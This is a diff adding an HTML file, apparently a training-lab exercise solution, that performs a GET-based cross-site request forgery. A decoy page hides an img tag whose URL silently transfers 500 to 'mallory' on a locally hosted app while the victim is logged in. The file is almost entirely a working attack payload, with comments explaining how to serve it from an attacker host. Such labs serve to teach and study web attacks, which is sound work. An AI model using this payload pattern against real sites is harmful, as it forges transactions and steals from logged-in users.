@@ -1,0 +1,12 @@
+<!doctype html>
+<!-- Exercise 5 solution: GET-based CSRF via an <img> tag.
+     The state change is driven over GET, so no form or script is even needed:
+     the browser auto-loads the "image", which is really a money transfer.
+     Serve from http://evil.local:9000 and open while logged in at level low. -->
+<html>
+  <body>
+    <p>Nothing to see here.</p>
+    <img src="http://127.0.0.1:8080/account/transfer?to=mallory&amount=500"
+         style="display:none" alt="">
+  </body>
+</html>
